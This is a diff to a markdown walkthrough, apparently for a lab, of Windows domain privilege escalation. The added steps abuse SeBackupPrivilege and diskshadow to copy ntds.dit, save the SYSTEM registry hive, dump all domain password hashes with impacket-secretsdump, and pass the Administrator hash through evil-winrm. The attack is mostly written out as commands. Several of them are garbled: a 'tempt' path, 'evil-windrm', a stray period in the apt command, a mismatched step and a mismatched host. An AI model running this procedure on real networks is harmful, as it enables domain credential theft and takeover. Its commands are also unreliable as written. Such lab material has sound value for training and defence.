@@ -47,6 +47,8 @@
 > ```
 * use unix2dos to make the spacing in copy.txt proper for windows.
 > `sudo unix2dos copy.txt`
+* Install impacket.
+> `sudo apt install python3-impacket.`
 ## Execution
 ### Windows 10 Exploit
 * On the Kali box, use evil-winrm to get into the Windows 10 box.
@@ -94,3 +96,12 @@
 > `Import-Module .\SeBackupPrivilegesUtils.dll`
 * Use diskshadow to make a copy of the windows server c drive.
 > `diskshadow /s copy.txt`
+* Copy the new copy of `ntds.dit` that is not in use from the x: drive.
+> `copy-FileSeBackupPrivilege X:\windows\ntds\ntds.dit C:\tempt\ntds.dit`
+* Use reg to get a system.back file.
+> `reg save hklm\system C:\temp\system.back`
+* Use evil-winrm's download feature to move `ntds.dit` and `system.back` onto the kali box.
+> `impacket-secretsdump -ntds ntds.dit -system system.back local`
+* This will display the hashes for every user on the entire domain. Copy the Administrator hash and use it to get into the Windows Server as Administrator with evil-winrm.
+> `evil-windrm -i _Windows 10 IP Address_ -u Administrator -H "_paste Administrator hash here_"`
+* If everything worked correctly you should now be in an escalated evil-winrm session on the Windows Server without even knowing what the Administrator password actually is.
